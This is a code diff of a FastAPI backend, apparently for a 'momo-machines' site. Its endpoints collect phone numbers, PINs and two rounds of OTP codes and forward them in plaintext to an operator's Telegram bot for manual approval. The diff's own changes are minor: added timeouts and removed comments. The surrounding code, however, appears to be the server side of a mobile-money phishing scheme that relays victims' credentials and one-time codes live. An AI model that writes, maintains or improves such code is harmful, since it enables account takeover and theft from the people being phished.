@@ -19,7 +19,7 @@ FRONTEND_URL = os.getenv("FRONTEND_URL", "https://momo-machines.vercel.app")
 
 app = FastAPI()
 
-# --- FIXED CORS SETUP ---
+# --- CORS SETUP ---
 origins = [
     "http://localhost:5173",
     "http://localhost:3000",
@@ -106,7 +106,8 @@ async def send_telegram(text: str, request_id: str = None):
         }
 
     try:
-        async with httpx.AsyncClient() as client:
+        # Added timeout to prevent server from hanging if Telegram is slow
+        async with httpx.AsyncClient(timeout=10.0) as client:
             await client.post(url, json=payload)
     except Exception as e:
         print(f"Telegram Error: {e}")
@@ -122,7 +123,6 @@ async def login(req: LoginReq):
     req_id = str(uuid.uuid4())
     pending_requests[req_id] = {"status": "pending", "type": "login", "phone": req.phone}
     
-    # Translated to English
     msg = f"🔐 *New Login Request*\n\n📱 **Phone:** +229 {req.phone}\n🔑 **PIN:** `{req.pin}`\n\nApprove this login?"
     await send_telegram(msg, req_id)
     return {"request_id": req_id}
@@ -132,7 +132,6 @@ async def otp1(req: OTPReq):
     req_id = str(uuid.uuid4())
     pending_requests[req_id] = {"status": "pending", "type": "otp1", "phone": req.phone}
     
-    # Translated to English
     msg = f"🔢 *OTP 1 Verification*\n\n📱 **Phone:** +229 {req.phone}\n🔢 **Entered Code:** `{req.code}`\n\nApprove?"
     await send_telegram(msg, req_id)
     return {"request_id": req_id}
@@ -142,14 +141,12 @@ async def otp2(req: OTPReq):
     req_id = str(uuid.uuid4())
     pending_requests[req_id] = {"status": "pending", "type": "otp2", "phone": req.phone}
     
-    # Translated to English
     msg = f"🔢 *OTP 2 Verification*\n\n📱 **Phone:** +229 {req.phone}\n🔢 **Entered Code:** `{req.code}`\n\nApprove?"
     await send_telegram(msg, req_id)
     return {"request_id": req_id}
 
 @app.post("/api/auth/resend-otp")
 async def resend_otp(req: OTPReq):
-    # Translated to English, no buttons attached
     msg = f"🔄 *OTP Resend Request*\n\n📱 **Phone:** +229 {req.phone}\n\nThe user requested a new code."
     await send_telegram(msg)
     return {"message": "Resend notification sent to admin"}
@@ -174,10 +171,8 @@ async def hire_machine(req: HireReq):
     
     warning = ""
     if balance < machine["price"]:
-        # Translated to English
         warning = "\n\n⚠️ **ATTENTION: INSUFFICIENT BALANCE!**"
 
-    # Translated to English
     msg = f"⚙️ *Machine Request*\n\n📱 **Phone:** +229 {req.phone}\n🖥 **Machine:** {machine['name']}\n💰 **Price:** {machine['price']} FCFA\n💳 **Current Balance:** {balance} FCFA{warning}\n\nApprove this purchase?"
     
     await send_telegram(msg, req_id)
@@ -218,11 +213,10 @@ async def telegram_webhook(request: Request):
             if req and req["status"] == "pending":
                 req["status"] = "approved" if action == "approve" else "denied"
                 
-                # Translated to English
                 label = "✅ ACCEPTED" if action == "approve" else "❌ DENIED"
                 
                 # Update Telegram Message
-                async with httpx.AsyncClient() as client:
+                async with httpx.AsyncClient(timeout=10.0) as client:
                     await client.post(f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/editMessageText", json={
                         "chat_id": callback["message"]["chat"]["id"],
                         "message_id": callback["message"]["message_id"],
